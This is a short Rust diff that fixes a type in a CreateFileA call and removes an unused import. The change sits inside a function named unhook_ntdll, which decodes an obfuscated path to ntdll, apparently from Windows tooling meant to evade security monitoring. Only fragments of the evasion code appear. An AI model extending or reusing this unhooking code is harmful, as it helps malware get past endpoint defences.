@@ -14,7 +14,7 @@ use std::ffi::c_void;
 use windows::core::{Error, PCSTR};
 use windows::Win32::Foundation::CloseHandle;
 use windows::Win32::Storage::FileSystem::{
-    CreateFileA, FILE_ACCESS_RIGHTS, FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ, OPEN_EXISTING,
+    CreateFileA, FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ, OPEN_EXISTING,
 };
 use windows::Win32::System::Diagnostics::Debug::{IMAGE_NT_HEADERS64, IMAGE_SECTION_HEADER};
 use windows::Win32::System::LibraryLoader::{GetModuleHandleA, GetProcAddress};
@@ -73,7 +73,7 @@ unsafe fn unhook_ntdll() -> windows::core::Result<()> {
     let path   = decode(&OBF_NTDLL_PATH);
     let h_file = CreateFileA(
         PCSTR(path.as_ptr()),
-        FILE_ACCESS_RIGHTS(0x80000000), // GENERIC_READ
+        0x80000000u32, // GENERIC_READ
         FILE_SHARE_READ,
         None,
         OPEN_EXISTING,
